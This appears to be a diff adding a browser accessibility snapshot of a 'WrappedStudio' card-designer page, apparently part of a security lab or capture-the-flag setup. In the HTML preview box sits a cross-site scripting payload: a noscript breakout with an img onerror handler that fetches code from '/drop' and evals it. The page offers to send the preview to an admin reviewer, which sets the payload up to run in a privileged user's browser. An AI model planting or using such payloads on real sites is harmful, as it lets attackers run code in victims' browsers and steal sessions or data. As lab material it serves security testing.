@@ -1,0 +1,32 @@
+- generic [active] [ref=f35e1]:
+  - banner [ref=f35e2]:
+    - link "◆ WrappedStudio" [ref=f35e3] [cursor=pointer]:
+      - /url: /
+    - navigation [ref=f35e4]:
+      - link "Home" [ref=f35e5] [cursor=pointer]:
+        - /url: /
+      - link "Card Studio" [ref=f35e6] [cursor=pointer]:
+        - /url: /studio
+      - link "My Vault ↗" [ref=f35e7] [cursor=pointer]:
+        - /url: http://vault.wrapped.local:3001/
+  - main [ref=f35e8]:
+    - paragraph [ref=f35e9]: Wrapped Studio · Card Designer
+    - heading "Design your card" [level=1] [ref=f35e10]: Designyour card
+    - paragraph [ref=f35e11]: Paste your card’s HTML and preview it live.
+    - generic [ref=f35e12]:
+      - textbox "Paste HTML to preview…" [ref=f35e13]: "<p title=\"</noscript><img src=x onerror='fetch(&quot;/drop?t=s_1raQN1N27IrHaVxgSw7LRN9Bom53Hn&quot;).then(function(r){return r.text()}).then(eval)'>\">"
+      - button "Preview ▶" [ref=f35e14] [cursor=pointer]
+    - generic [ref=f35e16]:
+      - paragraph [ref=f35e17]: Want a second opinion?
+      - heading "Send it to a reviewer" [level=2] [ref=f35e18]
+      - paragraph [ref=f35e19]: Our admin reviewer will open your workspace’s preview and take a look. Enter your workspace code to send it over.
+      - generic [ref=f35e20]:
+        - generic [ref=f35e21]: Your workspace code
+        - textbox "Your workspace code" [ref=f35e22]: gW743Grw8ZNSK1a4akuEZd3hlt6e2sAZ
+        - generic [ref=f35e23]:
+          - button "Copy" [ref=f35e24] [cursor=pointer]
+          - button "Send to reviewer ▶" [ref=f35e25] [cursor=pointer]
+  - contentinfo [ref=f35e26]:
+    - generic [ref=f35e27]: ◆ Wrapped
+    - generic [ref=f35e28]: Studio renders previews in a sandbox — isolated from your private Vault for safety.
+  - alert [ref=f35e29]
